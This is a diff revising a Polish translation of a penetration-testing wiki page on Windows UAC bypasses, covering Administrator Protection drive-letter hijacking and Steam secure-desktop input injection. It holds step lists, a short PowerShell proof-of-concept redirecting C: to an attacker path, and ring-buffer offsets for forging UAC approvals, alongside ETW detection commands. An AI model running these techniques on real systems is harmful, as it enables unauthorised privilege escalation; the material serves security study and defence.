-### Nowsze badania warte osobnego sprawdzenia
+### <span class="translation-source-anchor" id="newer-research-worth-checking-separately"></span>Nowsze badania warte osobnego sprawdzenia
 
-Niektóre łańcuchy opublikowane po 2024 roku nie przypominają już klasycznych przejęć rejestru `HKCU\Software\Classes`. Na przykład zatruwanie pamięci podręcznej kontekstu aktywacji może łączyć **zmianę mapowania dysku** i **przekierowanie DLL**, aby przejść z poziomu średniej do wysokiej integralności za pośrednictwem zaufanego interfejsu użytkownika / automatycznie podwyższanych uprawnień plików binarnych, takich jak `ctfmon.exe`, a następnie takich celów jak `fodhelper.exe`. Zamiast powielać tutaj obszerny PoC, sprawdź zwięzłe przykłady ładunków w:
+Niektóre łańcuchy ataków opublikowane po 2024 roku nie przypominają już klasycznych przejęć rejestru `HKCU\Software\Classes`. Na przykład zatruwanie pamięci podręcznej kontekstu aktywacji może łączyć **zmianę mapowania dysku** i **przekierowanie DLL** , aby przejść ze średniego do wysokiego poziomu integralności za pośrednictwem zaufanych interfejsów użytkownika / automatycznie podwyższających uprawnienia plików binarnych, takich jak `ctfmon.exe`, a później także celów takich jak `fodhelper.exe`. Zamiast powielać tutaj obszerny kod PoC, sprawdź zwięzłe przykłady ładunków w:
 
 {{#ref}}
 ../windows-local-privilege-escalation/windows-c-payloads.md
 {{#endref}}
 
-### Przejęcie litery dysku przez mapę urządzeń DOS dla sesji logowania w Administrator Protection (wersja preview)
+### <span class="translation-source-anchor" id="administrator-protection-preview-drive-letter-hijack-via-per-logon-session-dos-device-map"></span>Ochrona administratora (wersja zapoznawcza): przejęcie litery dysku za pośrednictwem mapy urządzeń DOS dla pojedynczej sesji logowania
 
 > [!NOTE]
-> Według stanu na sierpień 2026 r. Microsoft nadal opisuje Administrator Protection jako **wersję preview dla Insiderów**: wdrożenie z października 2025 r. zostało wycofane i jest planowane na późniejszy termin. Przed testowaniem tych łańcuchów upewnij się, że **Admin Approval Mode z Administrator protection** jest rzeczywiście włączony, a urządzenie zostało ponownie uruchomione; sam numer wersji 25H2 w standardowej kompilacji nie dowodzi, że ta funkcja jest aktywna.<sup>[[10]](#references)</sup>
+> Na sierpień 2026 r. Microsoft nadal opisuje Ochronę administratora jako **wersję zapoznawczą Insider**: wdrożenie z października 2025 r. zostało wycofane, a jego realizację zaplanowano na późniejszy termin. Przed testowaniem tych łańcuchów upewnij się, że **Tryb zatwierdzania przez administratora z ochroną administratora** jest rzeczywiście włączony, a urządzenie zostało uruchomione ponownie; sam standardowy ciąg wersji 25H2 nie dowodzi, że ta funkcja jest aktywna.<sup>[[10]](#references)</sup>
 
-Pełny opis powierzchni ataku `RAiLaunchAdminProcess` / UIAccess w kompilacjach preview Windows 11 25H2 znajdziesz na dedykowanej stronie:
+Pełny opis powierzchni ataku `RAiLaunchAdminProcess` / UIAccess w kompilacjach zapoznawczych systemu Windows 11 25H2 znajdziesz na dedykowanej stronie:
 
 {{#ref}}
 ../windows-local-privilege-escalation/uiaccess-admin-protection-bypass.md
 {{#endref}}
 
-Windows 11 25H2 „Administrator Protection” używa tokenów shadow-admin z mapami `\Sessions\0\DosDevices/<LUID>` przypisanymi do sesji. Katalog jest tworzony na żądanie przez `SeGetTokenDeviceMap` przy pierwszym rozpoznaniu ścieżki `\??`. Jeśli atakujący personifikuje token shadow-admin tylko na poziomie **SecurityIdentification**, katalog zostaje utworzony z atakującym jako **właścicielem** (dziedziczy `CREATOR OWNER`), co umożliwia tworzenie dowiązań liter dysków mających pierwszeństwo przed `\GLOBAL??`.<sup>[[7]](#references)</sup>
+Funkcja „Ochrona administratora” w Windows 11 25H2 używa tokenów administratora ukrytego z mapami `\Sessions\0\DosDevices/<LUID>` przypisanymi do sesji. Katalog jest tworzony leniwie przez `SeGetTokenDeviceMap` podczas pierwszego rozwiązywania ścieżki `\??`. Jeśli atakujący podszywa się pod token administratora ukrytego wyłącznie na poziomie **SecurityIdentification**, katalog zostaje utworzony z atakującym jako **właścicielem** (dziedziczy uprawnienie `CREATOR OWNER`), co umożliwia tworzenie dowiązań liter dysków mających pierwszeństwo przed `\GLOBAL??`.<sup>[[7]](#references)</sup>
 
 **Kroki:**
 
-1. Z sesji o niskich uprawnieniach wywołaj `RAiProcessRunOnce`, aby uruchomić `runonce.exe` z uprawnieniami shadow-admin bez wyświetlania monitu.
-2. Zduplikuj jego token podstawowy jako token **identyfikacyjny** i personifikuj go podczas otwierania `\??`, aby wymusić utworzenie `\Sessions\0\DosDevices/<LUID>` z atakującym jako właścicielem.
-3. Utwórz tam dowiązanie symboliczne `C:` wskazujące na kontrolowany przez atakującego zasób; kolejne operacje na systemie plików w tej sesji będą rozpoznawać `C:` jako ścieżkę atakującego, umożliwiając przejęcie DLL/plików bez wyświetlania monitu.
+1. Z sesji o niskich uprawnieniach wywołaj `RAiProcessRunOnce`, aby uruchomić niewymagający potwierdzenia proces `runonce.exe` administratora ukrytego.
+2. Powiel jego token podstawowy jako token **identyfikacyjny** i podszyj się pod niego podczas otwierania `\??`, aby wymusić utworzenie `\Sessions\0\DosDevices/<LUID>` z atakującym jako właścicielem.
+3. Utwórz tam dowiązanie symboliczne `C:` wskazujące na pamięć masową kontrolowaną przez atakującego; późniejsze operacje na systemie plików w tej sesji będą rozwiązywać ścieżkę `C:` do ścieżki atakującego, umożliwiając przejęcie biblioteki DLL lub pliku bez wyświetlania monitu.
 
-**PowerShell PoC (NtObjectManager):**
+**PoC w PowerShellu (NtObjectManager):**
 ```powershell
 $pid = Invoke-RAiProcessRunOnce
 $p = Get-Process -Id $pid
@@ -400,7 +400,7 @@ $auth = Get-NtTokenId -Authentication -Token $id
 New-NtSymbolicLink "\Sessions\0\DosDevices/$auth/C:" "\??\\C:\\Users\\attacker\\loot"
 ```
 
-Na hostach preview Administrator Protection rejestruje zatwierdzenia i niepowodzenia jako zdarzenia ETW **15031** i **15032** w ramach dostawcy `Microsoft-Windows-LUA`. Zdarzenia zawierają SID żądającego, ścieżkę aplikacji, wynik, zarządzane konto administratora i metodę uwierzytelniania, więc powtarzające się próby exploitów lub nieudane sterowanie interfejsem użytkownika nie pozostają bez śladu w telemetrii.<sup>[[10]](#references)</sup>
+Na hostach w wersji zapoznawczej funkcja Ochrona administratora rejestruje zatwierdzenia i niepowodzenia jako zdarzenia ETW **15031** i **15032** u dostawcy `Microsoft-Windows-LUA`. Zdarzenia zawierają identyfikator SID żądającego, ścieżkę aplikacji, wynik, zarządzane konto administratora i metodę uwierzytelniania, więc powtarzane próby wykorzystania luk lub nieudane sterowanie interfejsem nie pozostają niewidoczne dla telemetrii.<sup>[[10]](#references)</sup>
 
 ```cmd
 logman start AdminProtectionTrace -p {93c05d69-51a3-485e-877f-1806a8731346} -ets
@@ -410,27 +410,27 @@ logman stop AdminProtectionTrace -ets
 
 
 
-### Dane wejściowe secure desktop przekazywane przez zapisywalny pierścień pamięci współdzielonej
+### <span class="translation-source-anchor" id="secure-desktop-input-forwarded-through-a-writable-shared-memory-ring"></span>Przekazywanie danych wejściowych pulpitu zabezpieczonego przez współdzielony obszar pamięci z prawem zapisu
 
-Pomocniczy proces secure desktop może osłabić ochronę monitu UAC, jeśli użytkownik o średnim poziomie integralności może zapisywać dane do jego IPC wejściowego. W opisanym projekcie Steam wywołanie `IClientSecureDesktop::BStartStreaming` uruchamia `secure_desktop_capture.exe` jako SYSTEM na `winsta0\winlogon`. Udostępnia ono `Global\SecureDesktopInput_mem-IPCWrapper` użytkownikom z uprawnieniem `GENERIC_ALL`; proces pomocniczy odczytuje wpisy pierścienia i wywołuje `SendInput` na secure desktop. To coś innego niż UIAccess lub zmiana `PromptOnSecureDesktop`: dane wejściowe przekazuje proces już działający w tym środowisku. Zobacz [uruchamianie IPC usługi](../windows-local-privilege-escalation/abusing-auto-updaters-and-ipc.md#shared-memory-bootstrap-into-privileged-service-ipc), aby dowiedzieć się, jak klient dociera do tego handlera. <sup>[[15]](#references)[[16]](#references)</sup>
+Pomocnik pulpitu zabezpieczonego może podważyć monit UAC, jeśli użytkownik o średnim poziomie integralności może zapisywać dane w jego wejściowym mechanizmie IPC. W opisanej architekturze Steam metoda `IClientSecureDesktop::BStartStreaming` uruchamia `secure_desktop_capture.exe` jako SYSTEM na `winsta0\winlogon`. Udostępnia `Global\SecureDesktopInput_mem-IPCWrapper` z dostępem użytkownika `GENERIC_ALL`; pomocnik odczytuje wpisy z bufora pierścieniowego i wywołuje `SendInput` na pulpicie zabezpieczonym. To coś innego niż UIAccess lub zmiana `PromptOnSecureDesktop`: dane wejściowe przekazuje proces, który już działa na tym pulpicie. Zobacz [inicjalizację IPC usługi](../windows-local-privilege-escalation/abusing-auto-updaters-and-ipc.md#shared-memory-bootstrap-into-privileged-service-ipc), aby dowiedzieć się, jak klient dociera do tego modułu obsługi. <sup>[[15]](#references)[[16]](#references)</sup>
 
-Pierścień ma 128 slotów po 173 bajty. Liczniki zapisu i odczytu znajdują się pod adresami `0x414` i `0x418`, a slot `N` zaczyna się pod adresem `0x41c + 173*N`. Ustaw pierwszy bajt slotu na `0` dla danych w postaci jawnej, skopiuj bezpośrednio za nim 40-bajtową strukturę Windows `INPUT`, a następnie zwiększ licznik zapisu. W przypadku administratora o średnim poziomie integralności, który widzi monit zgody, naciśnięcie i zwolnienie klawisza `Y` może aktywować przycisk potwierdzający UAC po uruchomieniu pliku wykonywalnego żądającego podniesienia uprawnień; nie pozwala jednak odpowiedzieć na monit o poświadczenia dla użytkownika standardowego. **Zgoda użytkownika nadal ma znaczenie**: proces pomocniczy przekazuje dane wejściowe dopiero wtedy, gdy użytkownik zatwierdzi monit `InputEnabled` na bieżący 90-dniowy okres autoryzacji. Samo istnienie mapowania z prawami odczytu i zapisu nie dowodzi, że dane wejściowe docierają do monitu; podczas kontrolowanego testu porównaj licznik odczytu przed testem i po nim. <sup>[[15]](#references)[[16]](#references)</sup>
+Bufor pierścieniowy ma 128 slotów po 173 bajty. Liczniki zapisu i odczytu znajdują się pod adresami `0x414` i `0x418`, a slot `N` pod adresem `0x41c + 173*N`. Ustaw pierwszy bajt slotu na `0`, aby oznaczyć tekst jawny, skopiuj bezpośrednio za nim 40-bajtową strukturę Windows `INPUT`, a następnie zwiększ licznik zapisu. W przypadku administratora o średnim poziomie integralności, któremu wyświetla się monit zgody, naciśnięcie i zwolnienie klawisza `Y` może aktywować przycisk potwierdzający UAC po uruchomieniu pliku wykonywalnego żądającego podwyższenia uprawnień; nie może jednak odpowiedzieć na monit o poświadczenia standardowego użytkownika. **Bramka zgody nadal ma znaczenie**: pomocnik przekazuje dane wejściowe dopiero po zatwierdzeniu przez użytkownika monitu `InputEnabled` na bieżący, 90-dniowy okres autoryzacji. Samo mapowanie z prawem odczytu i zapisu nie dowodzi, że dane wejściowe docierają do monitu; porównaj licznik odczytu przed kontrolowanym testem i po nim. <sup>[[15]](#references)[[16]](#references)</sup>
 
 ## <span class="translation-source-anchor" id="references"></span>Źródła
 
 - [1] [LOLBAS: Iscsicpl.exe](https://lolbas-project.github.io/lolbas/Binaries/Iscsicpl/)
 - [2] [Microsoft Docs – Jak działa Kontrola konta użytkownika](https://learn.microsoft.com/windows/security/identity-protection/user-account-control/how-user-account-control-works)
-- [3] [UACME – Kolekcja technik obejścia UAC](https://github.com/hfiref0x/UACME)
-- [4] [WinPwnage – Skaner zgodności i program uruchamiający do obejścia UAC](https://github.com/rootm0s/WinPwnage)
-- [5] [Checkpoint Research – KONNI wykorzystuje AI do generowania backdoorów PowerShell](https://research.checkpoint.com/2026/konni-targets-developers-with-ai-malware/)
-- [6] [Check Point Research – Operacja TrueChaos: wykorzystanie podatności 0-Day przeciwko celom rządowym w Azji Południowo-Wschodniej](https://research.checkpoint.com/2026/operation-truechaos-0-day-exploitation-against-southeast-asian-government-targets/)
-- [7] [Project Zero – Omijanie ochrony administratora systemu Windows](https://projectzero.google/2026/26/windows-administrator-protection.html)
-- [8] [Sigma / Detection.FYI – Obejście UAC za pomocą zadania SilentCleanup](https://detection.fyi/sigmahq/sigma/windows/registry/registry_set/registry_set_bypass_uac_using_silentcleanup_task/)
-- [9] [R41N3RZUF477 – Obejścia UnifiedConsent, TabTip i Narrator Always Notify](https://github.com/hfiref0x/UACME/issues/173)
+- [3] [UACME – zbiór technik omijania UAC](https://github.com/hfiref0x/UACME)
+- [4] [WinPwnage – skaner zgodności i program uruchamiający do omijania UAC](https://github.com/rootm0s/WinPwnage)
+- [5] [Checkpoint Research – KONNI wykorzystuje sztuczną inteligencję do generowania backdoorów PowerShell](https://research.checkpoint.com/2026/konni-targets-developers-with-ai-malware/)
+- [6] [Check Point Research – Operacja TrueChaos: wykorzystanie luki 0-day przeciwko celom rządowym w Azji Południowo-Wschodniej](https://research.checkpoint.com/2026/operation-truechaos-0-day-exploitation-against-southeast-asian-government-targets/)
+- [7] [Project Zero – omijanie ochrony administratora w systemie Windows](https://projectzero.google/2026/26/windows-administrator-protection.html)
+- [8] [Sigma / Detection.FYI – omijanie UAC za pomocą zadania SilentCleanup](https://detection.fyi/sigmahq/sigma/windows/registry/registry_set/registry_set_bypass_uac_using_silentcleanup_task/)
+- [9] [R41N3RZUF477 – obejścia UnifiedConsent, TabTip i Narratora przy ustawieniu „Zawsze powiadamiaj”](https://github.com/hfiref0x/UACME/issues/173)
 - [10] [Microsoft Learn – Ochrona administratora](https://learn.microsoft.com/en-us/windows/security/application-security/application-control/administrator-protection/)
 - [11] [Google Project Zero – Wywoływanie lokalnych serwerów RPC systemu Windows z .NET](https://projectzero.google/2019/12/calling-local-windows-rpc-servers-from.html)
-- [12] [Kaspersky Securelist – HoneyMyte wzbogaca CoolClient o podpisany rootkit jądra Windows](https://securelist.com/honeymyte-coolclient-driver-rootkit/121028)
-- [13] [Group-IB – KGB RAT: w pełni niewykrywalny trojan Windows stworzony do szpiegowania, kradzieży i terroryzowania](https://www.group-ib.com/blog/kgb-rat-windows-fud-trojan/)
+- [12] [Kaspersky Securelist – HoneyMyte ulepsza CoolClient za pomocą podpisanego rootkita jądra systemu Windows](https://securelist.com/honeymyte-coolclient-driver-rootkit/121028)
+- [13] [Group-IB – KGB RAT: w pełni niewykrywalny trojan dla systemu Windows, stworzony do szpiegowania, kradzieży i zastraszania](https://www.group-ib.com/blog/kgb-rat-windows-fud-trojan/)
 - [14] [LOLBAS – ComputerDefaults.exe](https://lolbas-project.github.io/lolbas/Binaries/ComputerDefaults/)
 - [15] [Atredis – Otwieranie zaworu](https://atredis.com/blog/2026/10/28/turning-the-valve)
-- [16] [Atredis – Proof of concept do „Turning the Valve”](https://github.com/atredispartners/proof-of-concept/tree/main/turning-the-valve/code)
+- [16] [Atredis – Przykłady PoC do otwierania zaworu](https://github.com/atredispartners/proof-of-concept/tree/main/turning-the-valve/code)
